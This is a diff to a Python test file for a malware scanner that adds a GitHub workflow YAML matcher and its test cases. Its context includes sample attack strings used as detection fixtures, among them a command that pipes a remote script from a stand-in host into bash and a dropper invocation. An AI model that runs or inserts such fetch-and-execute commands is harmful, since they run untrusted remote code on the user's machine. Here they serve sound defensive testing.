@@ -1,5 +1,5 @@
-"""saw-detect runs the content, filename, npm manifest, destructive, obfuscation, heuristic, symlink and
-task package script matchers exactly as main does."""
+"""saw-detect runs the content, filename, npm manifest, destructive, obfuscation, heuristic, symlink, task
+package script and workflow matchers exactly as main does."""
 import json
 import re
 import shutil
@@ -13,6 +13,7 @@ from stayawake.bots.security.signatures import every_signature, load_signatures
 from stayawake.bots.security.targets.base import ScanOptions, Target
 from tests.support import samples
 from tests.support.editor_task_cases import write_task_cases
+from tests.support.workflow_cases import write_workflow_cases
 from tests.support.symlink_cases import named_target, run_main_symlink, stored_target, write_symlink_cases
 from tests.support.rust_probe import REPO_ROOT, ProbeCase
 
@@ -21,7 +22,8 @@ _DROPPER = samples.joined("node setup_", "bun.js")
 _REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
 _LONE_SURROGATE = re.compile("[\ud800-\udfff]")
 
-PORTED = ("content", "filename", "npm-manifest", "destructive", "obfuscation", "heuristic", "symlink", "task-package-script")
+PORTED = ("content", "filename", "npm-manifest", "destructive", "obfuscation", "heuristic", "symlink", "task-package-script",
+          "workflow-yaml")
 _TAKE_EVERY_SIGNATURE = ("destructive", "obfuscation", "heuristic", "task-package-script")
 
 _MAGIC_EXTS = (".woff2", ".woff", ".ttf", ".otf", ".eot", ".png", ".jpg", ".jpeg", ".gif", ".webp", ".bmp", ".ico", ".wasm",
@@ -148,7 +150,7 @@ class MatchersMatchMain(ProbeCase):
         _write_cases(cases)
         folders += [projects / "clean", projects / "infected", REPO_ROOT / "tests" / "bots" / "security", cases]
         linked = write_symlink_cases(self.work)
-        folders += [linked, write_task_cases(self.work / "tasks")]
+        folders += [linked, write_task_cases(self.work / "tasks"), write_workflow_cases(self.work / "workflows")]
         targets = [(Target(folder, folder.name, ScanOptions()), PORTED) for folder in folders]
         targets.append((Target(cases, "cases", ScanOptions(max_file_bytes=4096, scan_build_outputs=True)), PORTED))
         return targets + [(named_target(linked), ("symlink",)), (stored_target(cases), ("symlink",))]
@@ -179,7 +181,8 @@ class MatchersMatchMain(ProbeCase):
         tasks = '{"tasks": [{"command": "npm run build", "runOptions": {"runOn": "folderOpen"}}]}'
         cases = (("npm-manifest", {"app/package.json": unreadable}, "app/package.json"),
                  ("task-package-script", {".vscode/tasks.json": tasks, "app/package.json": unreadable}, "app/package.json"),
-                 ("task-package-script", {".vscode/tasks.json": unreadable.replace("scripts", "tasks")}, ".vscode/tasks.json"))
+                 ("task-package-script", {".vscode/tasks.json": unreadable.replace("scripts", "tasks")}, ".vscode/tasks.json"),
+                 ("workflow-yaml", {".github/workflows/big.yml": "on: push\nn: " + "1" * 4301 + "\n"}, ".github/workflows/big.yml"))
         for index, (name, files, unread) in enumerate(cases):
             folder = self.work / f"unreadable-{index}"
             for rel, text in files.items():
